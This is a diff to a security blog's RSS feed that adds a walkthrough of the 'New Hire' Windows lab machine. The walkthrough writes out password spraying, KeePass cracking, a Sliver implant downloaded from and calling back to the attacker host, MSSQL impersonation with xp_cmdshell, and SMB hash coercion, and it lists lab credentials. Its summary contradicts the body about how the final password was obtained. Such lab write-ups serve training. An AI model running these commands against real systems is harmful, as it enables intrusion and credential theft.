@@ -6,8 +6,253 @@
     <description>Recent content in Privilege-Escalation on Null Blog</description>
     <generator>Hugo</generator>
     <language>en</language>
-    <lastBuildDate>Sat, 05 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <lastBuildDate>Sun, 06 Dec 2026 00:00:00 +0000</lastBuildDate>
     <atom:link href="https://nvru.github.io/tags/privilege-escalation/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>New Hire - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/new_hire/</link>
+      <pubDate>Sun, 06 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/new_hire/</guid>
+      <description>Walkthrough for the New Hire machine (Easy Windows / OSCP-LK).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Series:</strong> OSCP-LK</li>
+<li><strong>Attacker IP:</strong> <code>10.200.133.224</code></li>
+<li><strong>Target Machine:</strong> <code>10.1.216.71</code></li>
+<li><strong>Hostname:</strong> <code>WIN-0MTGMLVOBBO</code></li>
+</ul>
+<p>This lab is a hosted version of the OSCP-LK set — machines in the style of the PEN-200 labs and exam, designed to sharpen enumeration, creative thinking, and exploitation techniques.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.216.71 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE       VERSION
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds?
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server Microsoft Terminal Services
+</span></span><span style="display:flex;"><span>| rdp-ntlm-info:
+</span></span><span style="display:flex;"><span>|   Target_Name: WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>|   NetBIOS_Domain_Name: WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>|   NetBIOS_Computer_Name: WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>|   DNS_Domain_Name: WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>|   DNS_Computer_Name: WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>|   Product_Version: 10.0.20348
+</span></span><span style="display:flex;"><span>|_  System_Time: 2026-12-06T07:40:44+00:00
+</span></span><span style="display:flex;"><span>5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>|_http-server-header: Microsoft-HTTPAPI/2.0
+</span></span><span style="display:flex;"><span>|_http-title: Not Found
+</span></span><span style="display:flex;"><span>49670/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Host script results:
+</span></span><span style="display:flex;"><span>| smb2-time:
+</span></span><span style="display:flex;"><span>|   date: 2026-12-06T07:40:44
+</span></span><span style="display:flex;"><span>|_  start_date: N/A
+</span></span><span style="display:flex;"><span>|_clock-skew: mean: -4s, deviation: 0s, median: -4s
+</span></span><span style="display:flex;"><span>| smb2-security-mode:
+</span></span><span style="display:flex;"><span>|   3.1.1:
+</span></span><span style="display:flex;"><span>|_    Message signing enabled but not required
+</span></span></code></pre></div><p>The scan exposed a standard Windows host:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Notes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>135</td>
+					<td>MSRPC</td>
+					<td>Windows RPC</td>
+			</tr>
+			<tr>
+					<td>139</td>
+					<td>NetBIOS</td>
+					<td>NetBIOS session service</td>
+			</tr>
+			<tr>
+					<td>445</td>
+					<td>SMB</td>
+					<td>Signing enabled but not required</td>
+			</tr>
+			<tr>
+					<td>3389</td>
+					<td>RDP</td>
+					<td><code>WIN-0MTGMLVOBBO</code></td>
+			</tr>
+			<tr>
+					<td>5985</td>
+					<td>WinRM</td>
+					<td>Microsoft HTTPAPI 2.0</td>
+			</tr>
+			<tr>
+					<td>49670</td>
+					<td>MSRPC</td>
+					<td>Dynamic RPC</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="smb">SMB</h3>
+<p>Null authentication did not work, but guest access was allowed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="Guest SMB shares" loading="lazy" src="/images/hsm/new_hire/01.png"></p>
+<p>The guest account had read access to the <code>HR</code> share. I also generated a hosts entry.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --generate-hosts-file /etc/hosts
+</span></span></code></pre></div><p><img alt="Generate hosts file" loading="lazy" src="/images/hsm/new_hire/02.png"></p>
+<h4 id="hr-share">HR Share</h4>
+<p>I connected to the share and listed its contents.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#ae81ff">\\\\</span>10.1.216.71<span style="color:#ae81ff">\\</span>HR -U <span style="color:#e6db74">&#39;guest&#39;</span>
+</span></span></code></pre></div><p><img alt="HR share contents" loading="lazy" src="/images/hsm/new_hire/03.png"></p>
+<p>I downloaded all three files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mget *
+</span></span></code></pre></div><p>The documents revealed a likely default password for new employees.</p>
+<p><img alt="New employee password" loading="lazy" src="/images/hsm/new_hire/04.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>MegaCorp2026!
+</span></span></code></pre></div><hr>
+<h2 id="user-enumeration">User Enumeration</h2>
+<p>Using RID brute forcing, I enumerated domain users.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --rid-brute
+</span></span></code></pre></div><p><img alt="RID brute force" loading="lazy" src="/images/hsm/new_hire/05.png"></p>
+<p><img alt="RID brute force continued" loading="lazy" src="/images/hsm/new_hire/06.png"></p>
+<p>I tested the discovered password against the user list.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u creds/users.txt -p <span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span> --continue-on-success
+</span></span></code></pre></div><p>The password was valid for <code>tim.torner</code> and <code>jose.catillo</code>.</p>
+<p><img alt="Password spray results" loading="lazy" src="/images/hsm/new_hire/07.png"></p>
+<h3 id="share-access">Share Access</h3>
+<p>Checking shares for <code>tim.torner</code> showed read access to the <code>IT</code> share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;tim.torner&#39;</span> -p <span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="tim.torner shares" loading="lazy" src="/images/hsm/new_hire/08.png"></p>
+<p><code>jose.catillo</code> did not have any additional share access.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;jose.catillo&#39;</span> -p <span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="jose.catillo shares" loading="lazy" src="/images/hsm/new_hire/09.png"></p>
+<hr>
+<h2 id="it-share">IT Share</h2>
+<p>I connected to the IT share as <code>tim.torner</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#ae81ff">\\\\</span>10.1.216.71<span style="color:#ae81ff">\\</span>IT -U <span style="color:#e6db74">&#39;tim.torner&#39;</span>
+</span></span></code></pre></div><p><img alt="IT share contents" loading="lazy" src="/images/hsm/new_hire/10.png"></p>
+<p>Among the files was a KeePass database (<code>.kdb</code>), a password manager vault.</p>
+<p>The database required a master password.</p>
+<p><img alt="KeePass password prompt" loading="lazy" src="/images/hsm/new_hire/11.png"></p>
+<p>I converted it to a crackable hash with <code>keepass2john</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>keepass2john keepass.kdb &gt; keepass.hash
+</span></span></code></pre></div><p><img alt="keepass2john" loading="lazy" src="/images/hsm/new_hire/12.png"></p>
+<p>Then cracked it with John and <code>rockyou</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john keepass.hash --wordlist<span style="color:#f92672">=</span>/usr/share/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+</span></span></code></pre></div><p><img alt="Cracked KeePass password" loading="lazy" src="/images/hsm/new_hire/13.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>princess
+</span></span></code></pre></div><p>The database was in an old format. In KeePass, I imported it via <strong>Database → Import</strong> and selected the <code>.kdb</code> file type.</p>
+<p><img alt="KeePass import" loading="lazy" src="/images/hsm/new_hire/14.png"></p>
+<p>The vault opened successfully.</p>
+<p><img alt="KeePass opened" loading="lazy" src="/images/hsm/new_hire/15.png"></p>
+<p>Inside it was a password for <code>fred.green</code>.</p>
+<p><img alt="fred.green credentials" loading="lazy" src="/images/hsm/new_hire/16.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>fred.green:7ERRI9Q0YEfvJYF
+</span></span></code></pre></div><hr>
+<h2 id="initial-access-as-fredgreen">Initial Access as fred.green</h2>
+<p>I verified the credentials and checked share access. <code>fred.green</code> had read/write access to the IT share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.216.71 -u <span style="color:#e6db74">&#39;fred.green&#39;</span> -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="fred.green shares" loading="lazy" src="/images/hsm/new_hire/17.png"></p>
+<p>I authenticated over WinRM.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.1.216.71 -u fred.green -p <span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as fred.green" loading="lazy" src="/images/hsm/new_hire/18.png"></p>
+<p>The user flag was on <code>fred.green</code>&rsquo;s desktop.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type C:\Users\fred.green\desktop\user.txt
+</span></span></code></pre></div><p><img alt="User flag" loading="lazy" src="/images/hsm/new_hire/19.png"></p>
+<p><code>fred.green</code> had no useful group memberships.</p>
+<p><img alt="fred.green groups" loading="lazy" src="/images/hsm/new_hire/20.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="mssql-discovery">MSSQL Discovery</h3>
+<p>On the root of <code>C:</code>, I found a <code>SQL2025</code> directory.</p>
+<p><img alt="SQL2025 directory" loading="lazy" src="/images/hsm/new_hire/21.png"></p>
+<p>I did not have permission to access it.</p>
+<p><img alt="Access denied" loading="lazy" src="/images/hsm/new_hire/22.png"></p>
+<p>Checking local listening ports revealed Microsoft SQL Server on its default port, <code>1433</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>netstat -ano
+</span></span></code></pre></div><p><img alt="netstat showing MSSQL" loading="lazy" src="/images/hsm/new_hire/23.png"></p>
+<hr>
+<h3 id="pivot-with-sliver">Pivot with Sliver</h3>
+<p>To reach the internal MSSQL service, I used a Sliver implant and SOCKS5 proxy.</p>
+<p>I generated a Windows payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>generate --mtls 10.200.133.224:443 --os windows --arch amd64 --format exe --save helper.exe
+</span></span></code></pre></div><p><img alt="Sliver generate" loading="lazy" src="/images/hsm/new_hire/24.png"></p>
+<p>I hosted the payload and downloaded it on the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -m http.server <span style="color:#ae81ff">8000</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>wget http<span style="color:#960050;background-color:#1e0010">:</span>//<span style="color:#ae81ff">10.200</span>.133.<span style="color:#ae81ff">224</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">8000</span>/helper.exe -o helper.exe
+</span></span></code></pre></div><p>I started the mTLS listener, caught the session, and started a SOCKS5 proxy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mtls -L 0.0.0.0 -l 443
+</span></span><span style="display:flex;"><span>socks5 start
+</span></span></code></pre></div><p><img alt="Sliver session and SOCKS5" loading="lazy" src="/images/hsm/new_hire/25.png"></p>
+<p>I added the proxy to <code>/etc/proxychains.conf</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>socks5 127.0.0.1 1081
+</span></span></code></pre></div><p><img alt="proxychains config" loading="lazy" src="/images/hsm/new_hire/26.png"></p>
+<hr>
+<h3 id="mssql-access">MSSQL Access</h3>
+<p>Through the proxy, I connected to MSSQL as <code>fred.green</code> using Windows authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>proxychains4 mssqlclient.py fred.green:<span style="color:#e6db74">&#39;7ERRI9Q0YEfvJYF&#39;</span>@10.1.216.71 -windows-auth
+</span></span></code></pre></div><p><img alt="mssqlclient connection" loading="lazy" src="/images/hsm/new_hire/27.png"></p>
+<p><img alt="MSSQL shell" loading="lazy" src="/images/hsm/new_hire/28.png"></p>
+<p>I tried to enable <code>xp_cmdshell</code>, but the current user did not have permission.</p>
+<p><img alt="xp_cmdshell permission denied" loading="lazy" src="/images/hsm/new_hire/29.png"></p>
+<p>I enumerated the databases. The available ones were <code>master</code>, <code>tempdb</code>, <code>model</code>, and <code>msdb</code>.</p>
+<p><img alt="Database enumeration" loading="lazy" src="/images/hsm/new_hire/30.png"></p>
+<p>I checked for impersonation opportunities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>enum_impersonate
+</span></span></code></pre></div><p><img alt="Impersonation results" loading="lazy" src="/images/hsm/new_hire/31.png"></p>
+<p>Impersonating <code>sa</code> as a database user did not work, but <code>exec_as_login</code> did.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>exec_as_user sa
+</span></span><span style="display:flex;"><span>exec_as_login sa
+</span></span></code></pre></div><p><img alt="exec_as_login sa" loading="lazy" src="/images/hsm/new_hire/32.png"></p>
+<p>As <code>sa</code>, I enabled <code>xp_cmdshell</code> and confirmed command execution.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>enable_xp_cmdshell
+</span></span><span style="display:flex;"><span>xp_cmdshell whoami
+</span></span></code></pre></div><p><img alt="xp_cmdshell enabled" loading="lazy" src="/images/hsm/new_hire/33.png"></p>
+<p><img alt="xp_cmdshell whoami" loading="lazy" src="/images/hsm/new_hire/34.png"></p>
+<hr>
+<h3 id="sysadmin">sysadmin</h3>
+<p>With command execution available, I coerced an SMB authentication to my listener using <code>xp_dirtree</code> and captured the hash with Responder.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>responder -I tun0
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>xp_dirtree \\10.200.133.224\test
+</span></span></code></pre></div><p><img alt="Responder captured sysadmin hash" loading="lazy" src="/images/hsm/new_hire/35.png"></p>
+<p>Instead of cracking the NetNTLMv2 hash, I used <code>xp_cmdshell</code> to get a reverse shell as <code>sysadmin</code>.</p>
+<p><img alt="Reverse shell as sysadmin" loading="lazy" src="/images/hsm/new_hire/36.png"></p>
+<p>After landing as <code>sysadmin</code>, I enumerated the profile and found an <code>ssh.lnk</code> file in <code>C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents</code>.</p>
+<p><img alt="sysadmin documents" loading="lazy" src="/images/hsm/new_hire/37.png"></p>
+<p>Reading the shortcut revealed the stored password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type ssh.lnk
+</span></span></code></pre></div><p><img alt="ssh.lnk contents" loading="lazy" src="/images/hsm/new_hire/38.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>sysadmin:RRxcgEJSpZPnQAR90
+</span></span></code></pre></div><hr>
+<h2 id="tools">Tools</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install netexec evil-winrm-py
+</span></span></code></pre></div><ul>
+<li><strong>Sliver:</strong> <a href="https://github.com/BishopFox/sliver">GitHub releases</a></li>
+<li><strong>Responder:</strong> <code>git clone https://github.com/lgandx/Responder</code></li>
+</ul>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>MegaCorp2026!                 # default new-employee password
+</span></span><span style="display:flex;"><span>tim.torner:MegaCorp2026!      # SMB
+</span></span><span style="display:flex;"><span>jose.catillo:MegaCorp2026!    # SMB
+</span></span><span style="display:flex;"><span>princess                      # KeePass master password
+</span></span><span style="display:flex;"><span>fred.green:7ERRI9Q0YEfvJYF    # WinRM / MSSQL
+</span></span><span style="display:flex;"><span>sysadmin:RRxcgEJSpZPnQAR90    # recovered from ssh.lnk
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:{user_flag}
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary</h2>
+<p>Guest SMB access exposed HR onboarding documents containing a default password, which worked for two enumerated users. One of those users could read the IT share, where a KeePass database yielded <code>fred.green</code> credentials and WinRM access. Local MSSQL was only reachable internally, so a Sliver SOCKS5 pivot was used to reach it. Inside MSSQL, <code>fred.green</code> could impersonate <code>sa</code>, enabling <code>xp_cmdshell</code> and coercing an SMB authentication that leaked the <code>sysadmin</code> NetNTLMv2 hash. Cracking that hash provided the final privileged credentials.</p>
+]]></content:encoded>
+    </item>
     <item>
       <title>Edge - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/edge/</link>
